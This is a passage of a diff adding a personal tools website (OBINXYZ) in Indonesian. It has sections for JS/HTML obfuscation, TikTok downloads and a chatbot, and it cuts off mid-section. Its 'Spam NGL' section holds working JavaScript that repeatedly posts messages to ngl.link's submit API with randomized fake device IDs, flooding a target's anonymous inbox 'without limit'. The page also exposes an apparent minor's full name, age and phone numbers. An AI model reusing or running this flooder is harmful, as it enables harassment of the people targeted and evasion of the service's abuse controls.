@@ -1,0 +1,3770 @@
+<!DOCTYPE html>
+
+<html class="dark" lang="id">
+<head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0, user-scalable=no" name="viewport"/>
+<title>OBINXYZ Personal Website</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+<script src="https://unpkg.com/@phosphor-icons/web"></script>
+<script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&amp;display=swap" rel="stylesheet"/>
+<script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          colors: {
+            'bg': '#020617',
+            'card': '#0f172a',
+            'text': '#f1f5f9',
+            'muted': '#94a3b8',
+            'border': '#1e293b',
+            'accent': '#3b82f6',
+            'accent-hover': '#2563eb'
+          }
+        }
+      }
+    }
+  </script>
+<style>
+        @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap');
+        
+        body {
+            font-family: 'Poppins', sans-serif;
+            background-color: #0f172a;
+            color: #e2e8f0;
+            scroll-behavior: smooth;
+        }
+        
+        .section {
+            opacity: 0;
+            transform: translateY(20px);
+            transition: opacity 0.6s ease-out, transform 0.6s ease-out;
+        }
+        
+        .section.visible {
+            opacity: 1;
+            transform: translateY(0);
+        }
+        
+        .progress-bar {
+            transition: width 1.5s ease-in-out;
+        }
+        
+        .waifu-card {
+            transition: all 0.3s ease;
+            transform-style: preserve-3d;
+        }
+        
+        .waifu-card:hover {
+            transform: translateY(-5px) rotateX(5deg);
+            box-shadow: 0 20px 25px -5px rgba(0, 0, 0, 0.3);
+        }
+        
+        @keyframes float {
+            0%, 100% {
+                transform: translateY(0);
+            }
+            50% {
+                transform: translateY(-10px);
+            }
+        }
+        
+        .floating {
+            animation: float 3s ease-in-out infinite;
+        }
+        
+        #musicToggle {
+            transition: all 0.3s ease;
+        }
+        #sidebar {
+  transition: transform 0.4s ease-in-out;
+}
+/* Glow & Neon Text */
+.glow-text {
+  text-shadow: 0 0 5px #3b82f6, 0 0 10px #3b82f6, 0 0 20px #2563eb;
+}
+
+/* Smooth Hover & Scale */
+.smooth-hover {
+  transition: all 0.3s ease;
+}
+.smooth-hover:hover {
+  transform: scale(1.05);
+  box-shadow: 0 0 15px rgba(59,130,246,0.6);
+}
+
+/* Animated Gradient Background */
+.animated-gradient {
+  background: linear-gradient(270deg, #3b82f6, #9333ea, #ec4899);
+  background-size: 600% 600%;
+  animation: gradientShift 8s ease infinite;
+}
+@keyframes gradientShift {
+  0% { background-position: 0% 50%; }
+  50% { background-position: 100% 50%; }
+  100% { background-position: 0% 50%; }
+}
+
+/* Section Fade-in Slide */
+.section {
+  opacity: 0;
+  transform: translateY(20px);
+  transition: opacity 0.6s ease-out, transform 0.6s ease-out;
+}
+.section.visible {
+  opacity: 1;
+  transform: translateY(0);
+}
+
+/* Glow Progress Bar */
+.progress-bar {
+  box-shadow: 0 0 10px rgba(59,130,246,0.7);
+  transition: width 1.5s ease-in-out;
+}
+
+/* Neon Card Border */
+.neon-card {
+  border: 1px solid rgba(59,130,246,0.5);
+  box-shadow: 0 0 15px rgba(59,130,246,0.3);
+  transition: all 0.3s ease;
+}
+.neon-card:hover {
+  box-shadow: 0 0 25px rgba(59,130,246,0.7);
+}
+    </style>
+</head>
+<body class="dark text-text overflow-x-hidden">
+<div class="fixed top-4 right-4 z-50">
+<button class="p-3 rounded-xl border border-accent text-accent text-xl bg-card shadow-lg" onclick="toggleSidebar()">
+<i class="ph ph-list"></i>
+</button>
+</div>
+<div class="fixed top-0 right-0 h-full w-64 bg-card border-l border-border shadow-2xl transform translate-x-full z-50" id="sidebar">
+<div class="flex justify-between items-center px-4 py-4 border-b border-border">
+<h2 class="font-bold text-lg text-white">Menu</h2>
+<button class="text-white text-2xl" onclick="toggleSidebar()"><i class="ph ph-x"></i></button>
+</div>
+<nav class="flex flex-col divide-y divide-border">
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('portofolio'); toggleSidebar();">📁 Portofolio OBINXYZ</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('privateFiles'); toggleSidebar();">☁️ OBINXYZ Cloud</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('apkbuilder'); toggleSidebar();">📲 Web to apk OBINXYZ</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('encode'); toggleSidebar();">🔒 Encode Hard JS</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('scan'); toggleSidebar();">🔍 Scan Phishing</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('music'); toggleSidebar();">🎵 Search Lagu</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('getcode'); toggleSidebar();">📄 Get Code</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('chatbotDeepSeek'); toggleSidebar();">🤖 Chat Bot DeepSeek</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('tiktok'); toggleSidebar();">📥 TikTok Downloader</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('encoderHtml'); toggleSidebar();">🔒 ENC HTML</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('binx'); toggleSidebar();">🔒 🔒 ENC HARD 2X </button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('decoder'); toggleSidebar();">🔐 DECODER BASE64</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('deploy'); toggleSidebar();">🚀 Deploy HTML</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('tofig'); toggleSidebar();">🌸 AI IMG TO FIGUR</button>
+<button class="text-left px-6 py-4 text-white hover:bg-blue-800" onclick="showSection('ngl'); toggleSidebar();">🚫SPAM NGL</button>
+</nav>
+</div>
+<main class="p-6 max-w-6xl mx-auto space-y-12">
+<div class="hidden fixed top-4 left-1/2 transform -translate-x-1/2 bg-red-600 text-white p-4 rounded-lg shadow-lg z-50 transition-opacity duration-200" id="notification">
+<span>Req hapus web ke tele,tele gw di portofolio</span>
+<button class="ml-4 text-white font-bold" onclick="closeNotification()">ㅤ</button>
+</div>
+<!-- upload file privat  Section -->
+<section id="privateFiles" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl border border-border text-white max-w-2xl mx-auto">
+    <h1 class="text-2xl font-bold text-cyan-400 mb-4">📂 Penyimpanan GitHub Privat</h1>
+    <div id="privateAccessDenied" class="hidden text-red-400 font-bold">❌ Akses ditolak. IP kamu tidak diizinkan.</div>
+    <div id="privateContent" class="hidden space-y-4">
+      <input type="file" id="privateFile" multiple class="w-full p-2 rounded bg-slate-800 border border-slate-700">
+      <button onclick="uploadToGithub()" class="w-full bg-green-600 hover:bg-green-700 text-white py-2 rounded">⬆️ Upload Banyak</button>
+      <div id="privateFileList" class="space-y-2"></div>
+    </div>
+  </div>
+</section>
+<section id="encoderHtml" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl shadow border border-border max-w-2xl mx-auto">
+    <h1 class="text-2xl font-bold text-center text-cyan-400">🔒 OBINXYZOffc HTML Encoder</h1>
+
+    <!-- Upload File HTML -->
+    <div>
+      <label class="block mb-2 font-semibold">📂 Upload File HTML</label>
+      <input type="file" id="encFile" accept=".html"
+             class="w-full p-2 rounded bg-gray-800 text-white border border-gray-700">
+    </div>
+
+    <!-- Textarea Input HTML -->
+    <div>
+      <label class="block mb-2 font-semibold">✍️ Atau Tempel Kode HTML</label>
+      <textarea id="encText" rows="6" placeholder="<!DOCTYPE html>..."
+                class="w-full p-2 rounded bg-gray-800 text-white border border-gray-700"></textarea>
+    </div>
+
+    <!-- Tombol Encode -->
+    <button onclick="encodeHTMLBase64()" 
+            class="w-full py-2 px-4 bg-cyan-600 hover:bg-cyan-700 rounded text-white font-semibold">
+      🚀 Encode Sekarang
+    </button>
+
+    <!-- Hasil -->
+    <div id="encResult" class="mt-6 hidden bg-gray-900 text-white p-4 rounded-lg border border-gray-700 overflow-auto"></div>
+  </div>
+</section>
+<!-- Encode Hard JS Section -->
+<section class="hidden" id="encode">
+<div class="card max-w-2xl w-full p-6 rounded-xl shadow-lg space-y-4 bg-card border border-border">
+<h1 class="text-2xl font-bold text-center text-cyan-400">OBINXYZx JS Encryptor Hard</h1>
+<div>
+<label class="block font-semibold mb-2">📂 Upload File JavaScript</label>
+<input accept=".js" class="w-full p-2 rounded-md bg-slate-800 text-white border border-slate-700" id="fileInput" type="file"/>
+</div>
+<div class="flex flex-col sm:flex-row gap-4">
+<button class="flex-1 py-2 px-4 bg-cyan-600 text-white rounded hover:bg-cyan-700 font-semibold" onclick="encodeHard()">🔒 Encode Hard</button>
+<button class="flex-1 py-2 px-4 bg-emerald-500 text-black rounded hover:bg-emerald-600 font-semibold" onclick="downloadOutput()">💾 Download .js</button>
+</div>
+</div>
+</section>
+<!-- Spam NGL Section - OBINXYZ -->
+<section id="ngl" style="font-family:Arial,sans-serif;background:#000;color:#fff;min-height:100vh;position:relative;overflow:hidden;padding:20px">
+
+  <!-- Background -->
+  <video autoplay muted loop playsinline style="position:fixed;top:0;left:0;width:100%;height:100%;object-fit:cover;z-index:-1;opacity:0.3">
+    <source src="https://files.catbox.moe/dyg26x.jpeg" type="jpeg/mpeg">
+  </video>
+
+  <!-- Wrapper -->
+  <div style="max-width:640px;margin:40px auto;background:rgba(255,255,255,0.9);border-radius:12px;padding:24px;box-shadow:0 8px 24px rgba(0,0,0,0.4);color:#111">
+    
+    <!-- Header -->
+    <h1 style="text-align:center;color:#111;margin-bottom:16px">💣 Spam NGL by 𝕆𝔹𝕀ℕ𝕏𝕐ℤ</h1>
+    <p style="text-align:center;color:#444;margin-bottom:20px">
+      Spam NGL tanpa limit 🚀 | Support developer via <a href="https://saweria.co/binxOFFC" target="_blank">qris</a> atau scan QR di bawah 👇
+    </p>
+
+    <div style="text-align:center;margin-bottom:20px">
+      <img src="https://files.catbox.moe/gypifq.jpeg" alt="QRIS DANA" style="max-width:220px;width:100%;border-radius:12px;box-shadow:0 4px 12px rgba(0,0,0,0.25)">
+    </div>
+
+    <!-- Form -->
+    <div style="display:flex;flex-direction:column;gap:12px">
+      <label>NGL Link:</label>
+      <input type="url" id="nglLink" placeholder="https://ngl.link/username" style="padding:10px;border-radius:6px;border:1px solid #ccc">
+
+      <label>Message:</label>
+      <textarea id="message" placeholder="Tulis pesan kamu..." style="padding:10px;border-radius:6px;border:1px solid #ccc;min-height:90px"></textarea>
+
+      <label>Delay (ms):</label>
+      <input type="number" id="delay" value="1000" min="100" style="padding:10px;border-radius:6px;border:1px solid #ccc">
+
+      <div style="display:flex;gap:10px;margin-top:10px">
+        <button id="startBtn" style="flex:1;padding:12px;border:none;border-radius:6px;background:#22c55e;color:#fff;font-weight:700;cursor:pointer">START 🚀</button>
+        <button id="stopBtn" style="flex:1;padding:12px;border:none;border-radius:6px;background:#ef4444;color:#fff;font-weight:700;cursor:pointer" disabled>STOP ✋</button>
+      </div>
+    </div>
+
+    <div id="results" style="margin-top:16px;max-height:260px;overflow-y:auto;background:#f3f4f6;border-radius:6px;padding:10px;border:1px solid #ddd;font-family:Consolas,monospace"></div>
+  </div>
+
+  <!-- Script -->
+  <script>
+    let isRunning=false,stopRequested=false,counter=0;
+    const startBtn=document.getElementById("startBtn");
+    const stopBtn=document.getElementById("stopBtn");
+    const results=document.getElementById("results");
+
+    startBtn.addEventListener("click",startSpam);
+    stopBtn.addEventListener("click",stopSpam);
+
+    async function startSpam(){
+      const nglLink=document.getElementById("nglLink").value.trim();
+      const msg=document.getElementById("message").value.trim();
+      const delay=parseInt(document.getElementById("delay").value);
+      if(!nglLink||!msg||isNaN(delay)||delay<100){alert("⚠️ Lengkapi semua input dengan benar!");return;}
+      let username;
+      try{
+        const url=new URL(nglLink);
+        username=url.pathname.split("/")[1];
+        if(!username)throw new Error();
+      }catch{alert("❌ Link NGL tidak valid! Format: https://ngl.link/username");return;}
+      isRunning=true;stopRequested=false;counter=0;
+      startBtn.disabled=true;stopBtn.disabled=false;
+      results.innerHTML=`<div>🚀 Mulai spam ke <b>${username}</b>...</div>`;
+      while(isRunning&&!stopRequested){
+        counter++;
+        const time=new Date().toLocaleTimeString();
+        const line=document.createElement("div");
+        line.textContent=`${counter}. [${time}] Mengirim...`;
+        results.appendChild(line);
+        const deviceId="anon-"+Math.random().toString(36).substring(2,9)+Date.now();
+        try{
+          const res=await fetch("https://ngl.link/api/submit",{method:"POST",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:`username=${encodeURIComponent(username)}&question=${encodeURIComponent(msg)}&deviceId=${deviceId}&gameSlug=&referrer=`});
+          const data=await res.json();
+          if(res.ok&&data.success){line.style.color="#22c55e";line.textContent=`${counter}. ✅ [${time}] Sent successfully!`;}
+          else throw new Error(data.message||"Success spam by OBINXYZ");
+        }catch(e){
+          line.style.color="#facc15";
+          line.textContent=`${counter}. ⚠️ [${time}] ${e.message}`;
+        }
+        results.scrollTop=results.scrollHeight;
+        await new Promise(r=>setTimeout(r,delay));
+      }
+      const end=document.createElement("div");
+      end.textContent=`📦 ${stopRequested?"STOPPED":"COMPLETED"} | Total: ${counter}`;
+      end.style.marginTop="10px";
+      results.appendChild(end);
+      startBtn.disabled=false;stopBtn.disabled=true;
+      isRunning=false;
+    }
+
+    function stopSpam(){
+      if(isRunning){
+        stopRequested=true;
+        stopBtn.disabled=true;
+        results.innerHTML+=`<div>🛑 Berhenti setelah ${counter} pesan...</div>`;
+      }
+    }
+  </script>
+</section>
+<section id="portofolio" class="space-y-6 hidden">
+  <div class="container mx-auto px-30 py-30 max-w-6xl text-white">
+    <header class="text-center mb-16">
+      <div class="flex justify-center mb-6">
+        <img src="https://files.catbox.moe/gfbc3r.png"
+             alt="Logo"
+             class="w-80 h-80 rounded-full object-cover border-4 border-indigo-500 floating">
+      </div>
+      <h1 class="text-4xl md:text-5xl font-bold mb-2 bg-gradient-to-r from-indigo-500 to-purple-600 bg-clip-text text-transparent">ROBIN A.S / atau dikenal OBINXYZ</h1>
+      <p class="text-lg text-gray-400 mb-4">Pelajar | Developer | Indonesia</p>
+      <div class="inline-block px-4 py-2 bg-indigo-900/50 rounded-full text-indigo-300">
+        <i class="fas fa-birthday-cake mr-2"></i>
+        <span id="birthdayCountdown">Loading...</span>
+      </div>
+    </header>
+
+    <section class="mb-16">
+      <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+        <h2 class="text-2xl font-semibold mb-4 text-indigo-400 flex items-center">
+          <i class="fas fa-user mr-3"></i> Tentang Saya
+        </h2>
+        <p class="mb-4 text-gray-300">
+          Halo! Nama saya OBINXYZ, seorang pelajar berusia <span id="age">16</span> tahun dari Indonesia. 
+          Saya memiliki passion di bidang pengembangan software dan senang mempelajari teknologi baru.
+        </p>
+        <p class="text-gray-300">
+          Saat ini saya fokus mengembangkan skill pemrograman dan berharap bisa menjadi developer profesional di masa depan.
+        </p>
+      </div>
+    </section>
+
+<section class="mb-16 section">
+  <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+    <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+      <i class="fas fa-code mr-3"></i> Skills & Kemampuan
+    </h2>
+    <div class="space-y-5">
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">JavaScript</span>
+          <span class="text-indigo-300" id="js-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="js-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Java</span>
+          <span class="text-indigo-300" id="java-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="java-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">HTML</span>
+          <span class="text-indigo-300" id="html-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="html-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">CSS</span>
+          <span class="text-indigo-300" id="css-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="css-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Python</span>
+          <span class="text-indigo-300" id="python-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="python-bar"></div>
+        </div>
+      </div>
+      <div>
+        <div class="flex justify-between mb-1">
+          <span class="text-gray-300">Sketchware</span>
+          <span class="text-indigo-300" id="sketchware-percent">0%</span>
+        </div>
+        <div class="w-full bg-gray-700 rounded-full h-2.5">
+          <div class="progress-bar bg-indigo-500 h-2.5 rounded-full" style="width: 0%" id="sketchware-bar"></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="mb-16 section">
+  <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+    <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+      <i class="fas fa-address-book mr-3"></i> Kontak OBINXYZ
+    </h2>
+    <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+      <a href="https://wa.me/6285717602516" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-green-600 p-3 rounded-full mr-4">
+          <i class="fab fa-whatsapp text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">WhatsApp</h3>
+          <p class="text-sm text-gray-400"></p>
+        </div>
+      </a>
+      <a href="https://t.me/obinexyezet" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-blue-500 p-3 rounded-full mr-4">
+          <i class="fab fa-telegram text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">Telegram</h3>
+          <p class="text-sm text-gray-400">@obinexyezet</p>
+        </div>
+      </a>
+      <a href="https://www.tiktok.com/@obinxploit" target="_blank" class="flex items-center p-4 bg-gray-700/50 hover:bg-gray-700 rounded-lg transition-colors duration-300">
+        <div class="bg-black p-3 rounded-full mr-4">
+          <i class="fab fa-tiktok text-white text-xl"></i>
+        </div>
+        <div>
+          <h3 class="font-medium">TikTok</h3>
+          <p class="text-sm text-gray-400">@obinxploit</p>
+        </div>
+      </a>
+    </div>
+  </div>
+</section>
+<section class="mb-16">
+  <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+    <h2 class="text-2xl font-semibold mb-6 text-indigo-400 flex items-center">
+      <i class="fas fa-heart mr-3"></i> My gweh🗿🗿
+    </h2>
+
+    <div class="flex flex-col md:flex-row gap-8 items-center">
+      
+      <!-- Kartu Profil -->
+      <div class="waifu-card w-full md:w-1/3 bg-gray-700/50 rounded-xl overflow-hidden border border-gray-600/50 shadow-lg transition relative">
+        <!-- Canvas Matrix -->
+        <canvas id="matrix-bg" class="absolute inset-0 w-full h-full"></canvas>
+
+        <!-- Gambar -->
+        <div class="relative flex justify-center items-center" style="height: 16rem; z-index: 1;">
+          <img 
+            src="https://files.catbox.moe/23jtt7.png" 
+            alt="Robin Asqi Syafuan"
+            class="max-h-full max-w-full object-contain rounded-t-xl"
+            style="image-rendering: -webkit-optimize-contrast; filter: contrast(1.08) saturate(1.1) brightness(1.05);"
+          >
+        </div>
+
+        <!-- Info -->
+        <div class="p-4 relative z-10 bg-gray-800/70 backdrop-blur-sm">
+          <h3 class="text-xl font-bold text-center text-indigo-300 mb-3">ROBIN ASQI SYAFUAN</h3>
+          <div class="grid grid-cols-2 gap-3 text-sm">
+            <div class="flex items-center"><i class="fas fa-birthday-cake mr-2 text-indigo-400"></i> <span>16th</span></div>
+            <div class="flex items-center"><i class="fas fa-calendar-day mr-2 text-indigo-400"></i> <span>25 Januari</span></div>
+            <div class="flex items-center col-span-2"><i class="fas fa-palette mr-2 text-indigo-400"></i><span>Agak hitam 😎</span></div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Tentang -->
+      <div class="flex-1">
+        <h3 class="text-xl font-semibold mb-4 text-indigo-300">Tentang gweh🗿🗿</h3>
+        <p class="text-gray-300 leading-relaxed">
+          Introvert pendiem, diem² mengejutkan 😏 — gak terlalu baik, soalnya kalau terlalu baik malah disakitin, ea~
+        </p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- MATRIX BACKGROUND SCRIPT -->
+<script>
+const canvas = document.getElementById("matrix-bg");
+const ctx = canvas.getContext("2d");
+canvas.width = canvas.offsetWidth;
+canvas.height = canvas.offsetHeight;
+
+const letters = "ABCDEFGHIJKLMNOPQRSTUVWXYZ123456789@#$%^&*()*&^%";
+const fontSize = 14;
+const columns = canvas.width / fontSize;
+const drops = Array(Math.floor(columns)).fill(1);
+
+function drawMatrix() {
+  ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
+  ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+  ctx.fillStyle = "#0f0";
+  ctx.font = fontSize + "px monospace";
+
+  for (let i = 0; i < drops.length; i++) {
+    const text = letters.charAt(Math.floor(Math.random() * letters.length));
+    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+    if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+      drops[i] = 0;
+    }
+    drops[i]++;
+  }
+}
+
+setInterval(drawMatrix, 40);
+
+window.addEventListener("resize", () => {
+  canvas.width = canvas.offsetWidth;
+  canvas.height = canvas.offsetHeight;
+});
+</script>
+    <footer class="text-center py-8">
+      <div class="bg-gray-800/50 rounded-xl p-6 backdrop-blur-sm border border-gray-700/50">
+        <p class="text-xl mb-4">Terima kasih telah mampir di website gweh 🙏</p>
+        <div class="flex justify-center space-x-6 mb-4">
+          <a href="https://wa.me/62882005385080" target="_blank" class="text-gray-400 hover:text-green-500"><i class="fab fa-whatsapp text-2xl"></i></a>
+          <a href="https://t.me/Cyber_OBINXYZ" target="_blank" class="text-gray-400 hover:text-blue-400"><i class="fab fa-telegram text-2xl"></i></a>
+        </div>
+        <p class="text-sm text-gray-500">© 2025 OBINXYZ.OFFC • All rights reserved.</p>
+      </div>
+    </footer>
+  </div>
+</section>
+
+
+
+<section id="music" class="hidden space-y-6">
+  <h1 class="text-2xl font-bold">🎵 Cari Lagu</h1>
+
+  <!-- Search Lagu Spotify -->
+  <div class="bg-card p-6 rounded-xl border border-border space-y-4">
+    <p class="text-muted">Cari lagu dari Spotify, contoh: <i>Night Changes</i></p>
+    <input type="text" id="spotifyQuery" placeholder="Nama lagu di Spotify..." class="w-full p-3 rounded bg-bg border border-border text-white" />
+    <button onclick="searchSpotify()" class="bg-green-600 hover:bg-green-700 text-white w-full p-3 rounded font-bold">🔍 Cari Lagu Spotify</button>
+    <div id="spotifyResult" class="space-y-4"></div>
+  </div>
+
+  <!-- Search Lagu YouTube -->
+  <div class="bg-card p-6 rounded-xl border border-border space-y-4">
+    <p class="text-muted">Cari lagu dari YouTube, contoh: <i>blue yung kai</i></p>
+    <input type="text" id="laguQuery" placeholder="Nama lagu..." class="w-full p-3 rounded bg-bg border border-border text-white" />
+    <button onclick="cariLagu()" class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold">🔍 Cari & Putar</button>
+    <div id="laguResult" class="space-y-4"></div>
+  </div>
+</section>
+<section id="chatbotDeepSeek" class="hidden space-y-4">
+  <h1 class="text-2xl font-bold">🤖 OBINXYZ DeepSeek AI</h1>
+  <div class="bg-card rounded-xl border border-border flex flex-col h-[80vh] overflow-hidden">
+    <!-- Header -->
+    <div class="bg-slate-800 p-4 text-center font-bold">OBINXYZ DeepSeek AI</div>
+    
+    <!-- Chat Box -->
+    <div id="chatBoxDeepSeek" class="flex-1 p-4 overflow-y-auto space-y-2"></div>
+    
+    <!-- Input + Button -->
+    <div class="flex items-center p-3 bg-slate-900 w-full overflow-hidden rounded-b-xl">
+      <input id="userInputDeepSeek" 
+             type="text" 
+             placeholder="Ketik pesan..." 
+             onkeypress="handleEnterDeepSeek(event)" 
+             class="flex-1 p-2 rounded bg-slate-700 text-white border border-slate-600 focus:outline-none">
+      <button onclick="sendMessageDeepSeek()" 
+              class="ml-2 flex-shrink-0 w-12 h-12 bg-accent hover:bg-accent-hover text-white font-bold rounded flex items-center justify-center">
+        ➤
+      </button>
+    </div>
+  </div>
+</section>
+
+<section id="apkbuilder" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl border border-border max-w-xl mx-auto">
+    <h1 class="text-2xl font-bold text-center text-green-400">📲 Buat APK dari Website</h1>
+
+    <div class="space-y-3 mt-4">
+      <input id="apkUrl" type="url" placeholder="Masukkan URL Website (https://...)" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <input id="apkEmail" type="email" placeholder="Email kamu (buat notif)" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <input id="apkName" type="text" placeholder="Nama Aplikasi ex:OBINXYZapp" class="w-full p-3 rounded bg-bg border border-border text-white" />
+      <button onclick="buatAPKBaru()" class="w-full mt-3 p-3 bg-green-600 hover:bg-green-700 text-white font-bold rounded">🚀 Buat APK</button>
+    </div>
+
+<div id="apkProgress" class="mt-6 hidden text-center text-sm text-cyan-300 font-mono"></div>
+<div id="apkHasil" class="mt-4 hidden text-white space-y-3 text-sm"></div>
+  </div>
+</section>
+
+<!-- ===== TikTok Downloader SECTION ===== -->
+<section id="tiktok" class="hidden space-y-6">
+  <div class="bg-card p-6 rounded-xl border border-border text-white">
+    <h1 class="text-2xl font-bold text-cyan-400 mb-4 text-center">📥 TikTok Downloader by OBINXYZ</h1>
+
+    <!-- Input & Buttons for Download -->
+    <input type="text" id="tiktokUrl" placeholder="Masukkan URL TikTok..."
+      class="w-full p-3 rounded bg-bg border border-border mb-3 text-white">
+    <div class="grid grid-cols-2 gap-3">
+      <button onclick="downloadVideoTiktok()" class="bg-green-600 hover:bg-green-700 text-white py-2 rounded font-bold">⬇️ Download Video</button>
+      <button onclick="downloadAudioTiktok()" class="bg-blue-600 hover:bg-blue-700 text-white py-2 rounded font-bold">🎧 Download Audio</button>
+    </div>
+
+    <!-- Result Box -->
+    <div id="resultTiktok" class="mt-6 space-y-4"></div>
+
+    <hr class="my-6 border-border">
+
+    <!-- Search TikTok Section -->
+    <h2 class="text-xl font-semibold text-indigo-400">🔎 Cari Video TikTok</h2>
+    <input type="text" id="searchTiktokQuery" placeholder="Cari video TikTok..."
+      class="w-full p-3 rounded bg-bg border border-border mb-3 text-white">
+    <button onclick="searchTiktok()" class="bg-accent hover:bg-accent-hover text-black font-bold py-2 w-full rounded">🔍 Cari Video</button>
+
+    <div id="searchTiktokResults" class="mt-6 space-y-6"></div>
+  </div>
+</section>
+<!-- Get Code Section -->
+<section class="hidden space-y-6" id="getcode">
+<h1 class="text-2xl font-bold">📄 Get Website Code</h1>
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="urlInput" placeholder="Masukkan URL lengkap (https://...)" type="url">
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold" onclick="ambilWebsite()">🌐 Ambil Website</button>
+<div class="hidden space-y-4" id="previewArea">
+<div class="flex gap-4 flex-wrap">
+<button class="bg-indigo-600 text-white px-4 py-2 rounded" onclick="tampilkanPreview()">👁️ Preview</button>
+<button class="bg-yellow-600 text-white px-4 py-2 rounded" onclick="tampilkanKode()">📜 Lihat Kode</button>
+<button class="bg-slate-700 text-white px-4 py-2 rounded" onclick="salinKode()">📋 Salin</button>
+<button class="bg-green-600 text-white px-4 py-2 rounded" onclick="kirimTelegram()">🚀 Kirim ke Telegram</button>
+</div>
+<iframe class="w-full h-[500px] bg-white rounded hidden" id="previewFrame"></iframe>
+<pre class="w-full h-[500px] bg-black text-green-400 p-3 rounded overflow-auto hidden" id="kodeHTML"></pre>
+</div>
+</input></section>
+<!-- Get Code Section -->
+<section class="space-y-6" id="binx" style="font-family:Consolas;background:#0f172a;color:#e2e8f0;padding:30px;border-radius:10px;max-width:800px;margin:auto">
+  <h2 style="color:#38bdf8">🧬 Encoder Hard - OBINXYZ</h2>
+  <p style="color:#94a3b8">Ubah kode HTML/JS menjadi <code>Base64</code> terenkripsi yang bisa langsung dijalankan kembali.</p>
+
+  <textarea id="input" placeholder="Tempel kode di sini..." style="width:100%;height:140px;background:#1e293b;color:#f8fafc;border:1px solid #334155;border-radius:8px;padding:10px"></textarea>
+
+  <div style="margin-top:10px;display:flex;gap:10px;flex-wrap:wrap">
+    <button onclick="encodeBase64()" style="padding:8px 16px;background:#38bdf8;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Encode 🔐</button>
+    <button onclick="encodeDouble()" style="padding:8px 16px;background:#0ea5e9;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Double Encode 🔁</button>
